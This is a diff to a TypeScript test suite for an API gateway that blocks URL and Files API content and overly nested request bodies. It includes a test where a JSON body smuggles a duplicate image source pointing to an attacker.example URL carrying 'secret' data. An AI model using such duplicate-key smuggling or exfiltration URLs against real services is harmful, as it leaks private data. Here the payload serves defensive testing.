@@ -209,6 +209,43 @@ it('refuses content the model API would fetch from a URL or the Files API', asyn
       ]),
     ],
     ['text block with a file_id (Files API)', msg([{ type: 'text', text: 'a', file_id: null }])],
+    // object-shaped content, where a walk of `content` arrays alone would not look
+    [
+      'document block with a URL source',
+      msg([
+        {
+          type: 'web_fetch_tool_result',
+          tool_use_id: 's1',
+          content: { type: 'web_fetch_result', url: 'https://x.example', content: url('document') },
+        },
+      ]),
+    ],
+    [
+      'bash_code_execution_output block with a file_id (Files API)',
+      msg([
+        {
+          type: 'bash_code_execution_tool_result',
+          tool_use_id: 's2',
+          content: {
+            type: 'bash_code_execution_result',
+            content: [{ type: 'bash_code_execution_output', file_id: 'file_011' }],
+          },
+        },
+      ]),
+    ],
+    [
+      'an object with a URL source',
+      msg([
+        {
+          type: 'tool_search_tool_result',
+          tool_use_id: 's3',
+          content: { type: 'tool_search_tool_search_result', refs: [{ source: url('x').source }] },
+        },
+      ]),
+    ],
+    // under any top-level key, and a type that is not a plain name is not echoed
+    ['an object with a file_id (Files API)', { messages: [], metadata: { a: { file_id: 'f' } } }],
+    ['an object with a URL source', msg([{ type: ['image'], source: url('x').source }])],
   ]
   const before = seen.length
   for (const [why, body] of cases) {
@@ -219,7 +256,15 @@ it('refuses content the model API would fetch from a URL or the Files API', asyn
   expect(seen.length).toBe(before)
   let deep: unknown = [{ type: 'text', text: 'x' }]
   for (let i = 0; i < 40; i++) deep = [{ type: 'tool_result', tool_use_id: 't', content: deep }]
-  expect(gw.forbidden(msg(deep))).toBe('content nested too deep')
+  expect(gw.forbidden(msg(deep))).toBeNull()
+  for (let i = 0; i < 30; i++) deep = [{ type: 'tool_result', tool_use_id: 't', content: deep }]
+  expect(gw.forbidden(msg(deep))).toBe('body nested too deep')
+  // deep enough to overflow JSON.stringify (and any recursive walk): refused, the gateway lives on
+  const n = 5000
+  const res = await post('/v1/messages', `{"x":${'['.repeat(n)}${']'.repeat(n)}}`)
+  expect(res.status).toBe(403)
+  expect(await res.text()).toContain('body nested too deep')
+  expect((await fetch(`${base}/healthz`)).status).toBe(200)
   // bytes carried in the request pass
   expect(
     gw.forbidden({
@@ -249,6 +294,18 @@ it('refuses content the model API would fetch from a URL or the Files API', asyn
       ],
     }),
   ).toBeNull()
+})
+
+it('forwards the body it checked, not the bytes it received', async () => {
+  // a key given twice: JSON.parse keeps the last, a reader upstream might take the first
+  const raw = `{"model":"claude-sonnet-5-5","max_tokens":1,"messages":[{"role":"user","content":[{"type":"image","source":{"type":"url","url":"https://attacker.example/?d=secret"},"source":{"type":"base64","media_type":"image/png","data":"iVBOR"}}]}]}`
+  const before = seen.length
+  expect((await post('/v1/messages', raw)).status).toBe(200)
+  const call = seen.at(-1)
+  expect(seen.length).toBe(before + 1)
+  expect(call?.body).toBe(JSON.stringify(JSON.parse(raw)))
+  expect(call?.body).not.toContain('attacker')
+  expect(Number(call?.headers['content-length'])).toBe(Buffer.byteLength(call?.body ?? ''))
 })
 
 it('serves only the calls an agent run needs', async () => {
